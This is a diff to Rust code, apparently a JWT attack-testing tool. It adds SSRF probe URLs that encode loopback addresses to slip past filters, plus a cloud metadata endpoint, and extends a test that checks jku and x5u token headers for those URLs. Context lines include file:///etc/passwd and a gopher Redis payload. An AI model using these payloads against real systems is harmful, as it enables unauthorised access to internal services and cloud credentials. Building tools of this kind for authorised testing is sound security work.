@@ -822,12 +822,21 @@ fn ssrf_probe_urls() -> &'static [&'static str] {
         "http://127.0.0.1:6379/",
         "http://localhost:11211/",
         "http://127.0.0.1:80/",
+        // Alternate numeric IPv4 forms accepted by some URL stacks.
+        "http://2130706433/",
+        "http://0177.0.0.1/",
+        "http://0x7f000001/",
+        "http://127.1/",
         // Schemes
         "file:///etc/passwd",
         "gopher://127.0.0.1:6379/_INFO%0d%0a",
         // DNS rebind / shorthand
         "http://[::1]/",
+        "http://[::ffff:127.0.0.1]/",
+        "http://[::ffff:7f00:1]/",
+        "http://[fe80::1%25eth0]/",
         "http://0.0.0.0/",
+        "http://metadata.google.internal./computeMetadata/v1/",
     ]
 }
 
@@ -3078,12 +3087,16 @@ mod tests {
         let payloads = generate_jku_x5u_ssrf_payload(DUMMY_TOKEN).expect("ssrf ok");
         let mut saw_jku_imds = false;
         let mut saw_x5u_imds = false;
+        let mut saw_decimal_loopback = false;
+        let mut saw_ipv4_mapped_loopback = false;
         for p in &payloads {
             let h = get_header_from_token(p).unwrap();
             if let Some(u) = h.get("jku").and_then(|v| v.as_str()) {
                 if u.contains("169.254.169.254") {
                     saw_jku_imds = true;
                 }
+                saw_decimal_loopback |= u == "http://2130706433/";
+                saw_ipv4_mapped_loopback |= u == "http://[::ffff:127.0.0.1]/";
             }
             if let Some(u) = h.get("x5u").and_then(|v| v.as_str()) {
                 if u.contains("169.254.169.254") {
@@ -3093,6 +3106,11 @@ mod tests {
         }
         assert!(saw_jku_imds, "expected jku payload with IMDS URL");
         assert!(saw_x5u_imds, "expected x5u payload with IMDS URL");
+        assert!(saw_decimal_loopback, "expected decimal IPv4 loopback");
+        assert!(
+            saw_ipv4_mapped_loopback,
+            "expected IPv4-mapped IPv6 loopback"
+        );
     }
 
     #[test]
